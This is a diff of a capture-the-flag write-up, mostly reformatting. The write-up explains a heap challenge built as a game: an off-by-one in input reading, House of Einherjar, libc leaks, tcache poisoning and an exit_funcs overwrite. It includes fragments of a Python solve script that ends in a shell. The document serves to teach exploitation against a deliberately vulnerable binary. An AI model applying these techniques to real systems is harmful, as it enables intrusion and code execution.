@@ -12,14 +12,16 @@ here](https://github.com/Coding-Competition-Team/hackac-2024/tree/main/pwn/anshi
 
 Libc version: 2.35
 
-When writing this challenge, I wanted to create a more subtle heap challenge than the usual "notepad" kind of challenge.
-At the same time, I wanted to make it more fun by incorporating a game into it, quite similar to [RPS
-2.0](https://github.com/Coding-Competition-Team/HACK-AC-2022/tree/main/Pwn/RPS%202.0). So I decided to create a Genshin
-Impact clone just for fun :)
+When writing this challenge, I wanted to create a more subtle heap challenge
+than the usual "notepad" kind of challenge. At the same time, I wanted to make
+it more fun by incorporating a game into it, quite similar to [RPS
+2.0](https://github.com/Coding-Competition-Team/HACK-AC-2022/tree/main/Pwn/RPS%202.0).
+So I decided to create a Genshin Impact clone just for fun :)
 
 # Analysis
 
-Source code is provided in the repo. Its pretty long so I'll only analyze the important functions here.
+Source code is provided in the repo. Its pretty long so I'll only analyze the
+important functions here.
 
 Player has a struct to keep track of stats.
 
@@ -34,15 +36,19 @@ struct player {
 };
 ```
 
-In the main loop, we can do the following actions: Enter Level, Purchase Item, View Inventory or Use Item.
+In the main loop, we can do the following actions: Enter Level, Purchase Item,
+View Inventory or Use Item.
 
-The level isn't so important as we just need sufficient coins to brew items. In the shop, we can brew custom potions and
-assign it a name. The potions are stored using `malloc(len)`, where `len` is the length returned by the `read_str`
-function. We can rebrew potions which is just editing the data stored in the chunk.
+The level isn't so important as we just need sufficient coins to brew items. In
+the shop, we can brew custom potions and assign it a name. The potions are
+stored using `malloc(len)`, where `len` is the length returned by the `read_str`
+function. We can rebrew potions which is just editing the data stored in the
+chunk.
 
-We also have a wishing well that just does `malloc(0)` and stores it in the inventory. This will be important later on.
+We also have a wishing well that just does `malloc(0)` and stores it in the
+inventory. This will be important later on.
 
-```c
+```c collapse={2-19, 23-40, 42-64, 66-85}
 void shop(struct player *p) {
   char buf[0x1000];
   int len = 0;
@@ -135,10 +141,11 @@ void shop(struct player *p) {
 }
 ```
 
-When we use a potion, the data in the potion is read to see what effects it can give according to some preset potions,
-and subsequently it is freed. Following best practices, the pointer to it is also set to `NULL`. So secure!
+When we use a potion, the data in the potion is read to see what effects it can
+give according to some preset potions, and subsequently it is freed. Following
+best practices, the pointer to it is also set to `NULL`. So secure!
 
-```c
+```c collapse={17-40}
 void use_item(struct player *p) {
   if (!view_inventory(p)) {
     return;
@@ -231,11 +238,13 @@ int read_str(char *buf, int len) {
 
 # Vulnerability
 
-We see in the above `read_str` function an off-by-one vulnerability! The `len` field is used to specify how many
-characters to read. However, the loop actually reads `len + 1` characters, which makes it vulnerable.
+We see in the above `read_str` function an off-by-one vulnerability! The `len`
+field is used to specify how many characters to read. However, the loop actually
+reads `len + 1` characters, which makes it vulnerable.
 
-This can be exploited in the potion rebrewing functionality, since length is determined by the length of user input
-earlier during brewing. Let's say we input a potion of name length 0x18. The chunk would be
+This can be exploited in the potion rebrewing functionality, since length is
+determined by the length of user input earlier during brewing. Let's say we
+input a potion of name length 0x18. The chunk would be
 
 ```
 0x00: 0x0000000000000000 0x0000000000000021
@@ -251,12 +260,13 @@ When we rebrew, we can read 0x19 characters in.
 0x20: 0x6262626262626262 0x0000000000080061 (forest, overwritten!)
 ```
 
-Thus, we have control over the `size` field of the adjacent chunk. From here, we can use the well-known House of
-Einherjar to proceed.
+Thus, we have control over the `size` field of the adjacent chunk. From here, we
+can use the well-known House of Einherjar to proceed.
 
 # House of Einherjar
 
-In the earlier example, the adjacent chunk was forest. What if it were another regular chunk?
+In the earlier example, the adjacent chunk was forest. What if it were another
+regular chunk?
 
 
 Before:
@@ -274,8 +284,8 @@ After:
 0x20: 0x6262626262626262 0x0000000000000100 (chunk overwritten with a null byte)
 ```
 
-As we know, the `size` field contains some metadata in the smallest nibble. We see what flags it corresponds to in libc
-source code:
+As we know, the `size` field contains some metadata in the smallest nibble. We
+see what flags it corresponds to in libc source code:
 
 ```c
 #define PREV_INUSE 0x1
@@ -283,8 +293,8 @@ source code:
 #define NON_MAIN_ARENA 0x4
 ```
 
-So a change of size from 0x101 to 0x100 will unset the `PREV_INUSE` flag. This flag is referenced when freeing an
-unsorted-sized chunk.
+So a change of size from 0x101 to 0x100 will unset the `PREV_INUSE` flag. This
+flag is referenced when freeing an unsorted-sized chunk.
 
 ```c
 struct malloc_chunk {
@@ -357,8 +367,9 @@ unlink_chunk (mstate av, mchunkptr p)
 ...
 ```
 
-So we see it consolidates the chunk with the previous (supposedly freed) chunk, by reading the `prev_size` field, which
-according to freed chunk structure, is the address just before the size field.
+So we see it consolidates the chunk with the previous (supposedly freed) chunk,
+by reading the `prev_size` field, which according to freed chunk structure, is
+the address just before the size field.
 
 ```
 0x00: 0x0000000000000000 0x0000000000000021
@@ -367,18 +378,21 @@ according to freed chunk structure, is the address just before the size field.
       (aka here)
 ```
 
-So, with control over `prev_size` and `prev_inuse`, we can trick libc into consolidating the chunk that's about to be
-freed with a region we control in the initial chunk. However, there are 2 checks we need to bypass:
+So, with control over `prev_size` and `prev_inuse`, we can trick libc into
+consolidating the chunk that's about to be freed with a region we control in the
+initial chunk. However, there are 2 checks we need to bypass:
 
-1. "corrupted size vs. prev_size while consolidating": the `prev_size` field of the escond chunk must match the `size`
-   of the first chunk.
+1. "corrupted size vs. prev_size while consolidating": the `prev_size` field of
+   the escond chunk must match the `size` of the first chunk.
 2. "corrupted double-linked list": `p->fd->bk == p` and `p->bk->fd == p`.
 
-`prev_size` is also used as the negative offset from second chunk to first chunk. So, where we place our fake chunk
-relative to second chunk will become the `size` field of fake chunk, as well as `prev_size` field of second chunk.
+`prev_size` is also used as the negative offset from second chunk to first
+chunk. So, where we place our fake chunk relative to second chunk will become
+the `size` field of fake chunk, as well as `prev_size` field of second chunk.
 
-Here, `p` refers not to second chunk but to fake chunk. So the fake chunk must have the correct `fd` and `bk` pointers
-that fulfill the condition. One easy way to do this with a heap leak is to make it point to itself.
+Here, `p` refers not to second chunk but to fake chunk. So the fake chunk must
+have the correct `fd` and `bk` pointers that fulfill the condition. One easy way
+to do this with a heap leak is to make it point to itself.
 
 Our fake chunk and second chunk should look like this:
 
@@ -406,10 +420,11 @@ After freeing, we've now got consolidation, then what happens?
 0x60: 0x0000000000000000 0x0000000000000000 
 ```
 
-Our first chunk now overlaps the fake chunk. Using the rebrew function, we can now view and edit `fd` and `bk` of the
-fake unsorted chunk!
+Our first chunk now overlaps the fake chunk. Using the rebrew function, we can
+now view and edit `fd` and `bk` of the fake unsorted chunk!
 
 Note the following behaviour of unsorted chunks:
+
 ```c
 /*
    Unsorted chunks
@@ -429,19 +444,22 @@ Note the following behaviour of unsorted chunks:
 #define initial_top(M)              (unsorted_chunks (M))
 ```
 
-So, the unsorted chunk is like a temporary "forest" - it wants to be serviced in place of forest. This means some
-`malloc()` operations on top also happen to unsorted chunks, allowing it to even do stuff like splitting and servicing
-smaller chunks, while retaining its unsortedness without going into smallbin. This chunk is known as the last remainder
-chunk.
+So, the unsorted chunk is like a temporary "forest" - it wants to be serviced in
+place of forest. This means some `malloc()` operations on top also happen to
+unsorted chunks, allowing it to even do stuff like splitting and servicing
+smaller chunks, while retaining its unsortedness without going into smallbin.
+This chunk is known as the last remainder chunk.
 
-Also, we can leak libc through a few tricks. The fake chunk contains `main_arena` which we can use to leak libc.
-However, since we're printing using `printf` and `%s`, we can't view the fake chunk directly from `view_inventory`
-because of the null bytes. However, if we can get a chunk that aligns with the fake chunk without overwriting the `fd`
-ptr, we can then leak libc.
+Also, we can leak libc through a few tricks. The fake chunk contains
+`main_arena` which we can use to leak libc. However, since we're printing using
+`printf` and `%s`, we can't view the fake chunk directly from `view_inventory`
+because of the null bytes. However, if we can get a chunk that aligns with the
+fake chunk without overwriting the `fd` ptr, we can then leak libc.
 
-In the wishing well, the behaviour of `malloc(0)` is just to allocate the smallest chunk available, `0x21`. Therefore,
-this allows us to allocate a chunk at the top of our fake chunk without overwriting anything, hence allowing us to leak
-libc.
+In the wishing well, the behaviour of `malloc(0)` is just to allocate the
+smallest chunk available, `0x21`. Therefore, this allows us to allocate a chunk
+at the top of our fake chunk without overwriting anything, hence allowing us to
+leak libc.
 
 ```
 0x00: 0x0000000000000000 0x0000000000000061
@@ -458,11 +476,12 @@ attack `exit_funcs` or perform House of Apple . I chose to do `exit_funcs` here.
 
 # Exploitation
 
-First, we need heap leak for the above. This can be gotten from (again!) the off-by-one in `read_str`, now on
-`username`, because in the player struct, `name` is right before the `inv[]` array. So by making sure `name` has no null
+First, we need heap leak for the above. This can be gotten from (again!) the
+off-by-one in `read_str`, now on `username`, because in the player struct,
+`name` is right before the `inv[]` array. So by making sure `name` has no null
 byte, we can leak the pointer to `inv[0]`.
 
-```py
+```py title="solve.py"
 p.sendline(b"a"*32)
 
 # clear lvl 1 to earn enough gold for heap exploit
@@ -478,11 +497,13 @@ print(hex(heap_base))
 use(p, 0)
 ```
 
-Before doing House of Einherjar, we need to first block off tcache for our second chunk, because tcache chunks aren't
-"freed" in the usual sense (it bypasses a lot of the logic in `free()`), and so consolidation won't occur. We can also
-use these chunks to "poison" our hp to 0, so we can exit smoothly later when we enter the next level.
+Before doing House of Einherjar, we need to first block off tcache for our
+second chunk, because tcache chunks aren't "freed" in the usual sense (it
+bypasses a lot of the logic in `free()`), and so consolidation won't occur. We
+can also use these chunks to "poison" our hp to 0, so we can exit smoothly later
+when we enter the next level.
 
-```py
+```py title="solve.py"
 # setup the heap
 for i in range(7):
     # fill up tcache so that the consolidated chunk doesn't go to tcache
@@ -497,11 +518,13 @@ for i in range(7):
     exit(0);
 ```
 
-Now, we can setup our target chunks and free the previous tcache chunks. Chunk 7 is just any big chunk so we can play
-more with target size later. Chunk 8 is the second chunk to overwrite, and chunk 9 prevents consolidation with the
-forest so our chunk is placed in unsorted bin instead of becoming new forest (forward consolidation is ok).
+Now, we can setup our target chunks and free the previous tcache chunks. Chunk 7
+is just any big chunk so we can play more with target size later. Chunk 8 is the
+second chunk to overwrite, and chunk 9 prevents consolidation with the forest so
+our chunk is placed in unsorted bin instead of becoming new forest (forward
+consolidation is ok).
 
-```py
+```py title="solve.py"
 purchase(p, b"a"*0x1f8) # 7 - our controlled chunk
 purchase(p, b"a"*0xf0) # 8 - consolidated chunk
 purchase(p, b"a"*0x20) # 9 - separate from wilderness
@@ -531,7 +554,7 @@ if (nextchunk != av->top) {
 
 Now, we perform House of Einherjar.
 
-```py
+```py title="solve.py"
 # the off-by-one will change chunk_8 PREV_INUSE bit to 0 cos of the appended null byte
 payload = flat(
     0x0, 0x1f0, # 0x1f0 must match the size to pass corrupted size vs. prev_size
@@ -545,10 +568,11 @@ edit(p, 7, payload)
 use(p, 8)
 ```
 
-Here we want to use wishing well to leak libc. We need to do it twice, because the very first chunk for heap leak was
-also size 0x21 (we could have avoided this if we made the first chunk part of the tcache setup step)
+Here we want to use wishing well to leak libc. We need to do it twice, because
+the very first chunk for heap leak was also size 0x21 (we could have avoided
+this if we made the first chunk part of the tcache setup step)
 
-```py
+```py title="solve.py"
 wish(p)
 
 # leak libc base (chunk_8 is in unsorted bin)
@@ -559,9 +583,12 @@ libc_base = leak - 0x219fc0
 print(hex(libc_base))
 libc.address = libc_base
 ```
-We can now exploit last remainder chunk mechanism to do 2 small writes, which is necessary for `exit_funcs` route.
-(House of Apple only needs 1 large write, it's a viable alternative). These are the targets we're interested in:
-```py
+
+We can now exploit last remainder chunk mechanism to do 2 small writes, which is
+necessary for `exit_funcs` route. (House of Apple only needs 1 large write, it's
+a viable alternative). These are the targets we're interested in:
+
+```py title="solve.py"
 def encrypt(pos, ptr):
     return (pos >> 12) ^ ptr
 
@@ -582,11 +609,12 @@ write1 = flat(
 )
 ```
 
-Here, we don't mind using tcache chunks anymore. In fact, it's even easier to exploit than fastbin precisely because it
-skips so much logic. However, make sure to alloc at least 2 chunks, if not the `fd` we overwrite is just null and won't
-be placed at target address.
+Here, we don't mind using tcache chunks anymore. In fact, it's even easier to
+exploit than fastbin precisely because it skips so much logic. However, make
+sure to alloc at least 2 chunks, if not the `fd` we overwrite is just null and
+won't be placed at target address.
 
-```py
+```py title="solve.py"
 # extra 1 chunk per tcache bin so that we can overwrite an existing chunk ptr
 # if we only used 1 chunk per bin, tcache will see that number of chunks freed < number of chunks we want
 # and not allocate us target0 and target1 (it will be taken from new addresses instead)
@@ -617,9 +645,10 @@ payload = flat(
 edit(p, 7, payload)
 ```
 
-Lastly, we free the poisoned tcache chunks and get our write primitives! Upon exit, we will get our shell.
+Lastly, we free the poisoned tcache chunks and get our write primitives! Upon
+exit, we will get our shell.
 
-```py
+```py title="solve.py"
 purchase(p, b"b"*0x10)
 purchase(p, b"c"*0x30)
 
